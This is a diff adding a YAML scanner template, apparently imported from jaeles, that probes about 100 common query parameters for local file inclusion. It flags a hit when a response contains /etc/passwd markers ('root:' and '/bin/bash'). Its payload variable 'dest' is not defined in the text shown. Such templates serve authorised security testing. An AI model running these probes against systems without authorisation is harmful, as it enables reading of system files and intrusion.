@@ -1,0 +1,129 @@
+id: jaeles-lfi-param-01
+name: LFI on Parameter
+severity: high
+tags:
+- lfi
+- jaeles
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /?{{name}}={{payload}}
+  attack: clusterbomb
+  payloads:
+    name:
+    - id
+    - action
+    - page
+    - name
+    - password
+    - url
+    - email
+    - type
+    - username
+    - file
+    - title
+    - code
+    - q
+    - submit
+    - user
+    - token
+    - delete
+    - message
+    - t
+    - c
+    - data
+    - mode
+    - order
+    - lang
+    - p
+    - key
+    - status
+    - start
+    - charset
+    - description
+    - s
+    - post
+    - next
+    - login
+    - search
+    - content
+    - comment
+    - step
+    - ajax
+    - debug
+    - state
+    - query
+    - f
+    - error
+    - save
+    - sort
+    - format
+    - tab
+    - offset
+    - edit
+    - preview
+    - filter
+    - update
+    - from
+    - view
+    - a
+    - limit
+    - do
+    - plugin
+    - theme
+    - text
+    - test
+    - path
+    - language
+    - height
+    - logout
+    - pass
+    - dir
+    - show
+    - h
+    - value
+    - filename
+    - include
+    - redirect
+    - year
+    - group
+    - template
+    - version
+    - subject
+    - m
+    - download
+    - u
+    - confirm
+    - width
+    - w
+    - callback
+    - size
+    - date
+    - source
+    - to
+    - op
+    - method
+    - uid
+    - tag
+    - category
+    - target
+    - ids
+    - term
+    - new
+    - locale
+    payload:
+    - '@{{dest}}'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "root:") || contains(body, "root:"))
+  - type: dsl
+    dsl:
+    - (contains(header, "/bin/bash") || contains(body, "/bin/bash"))
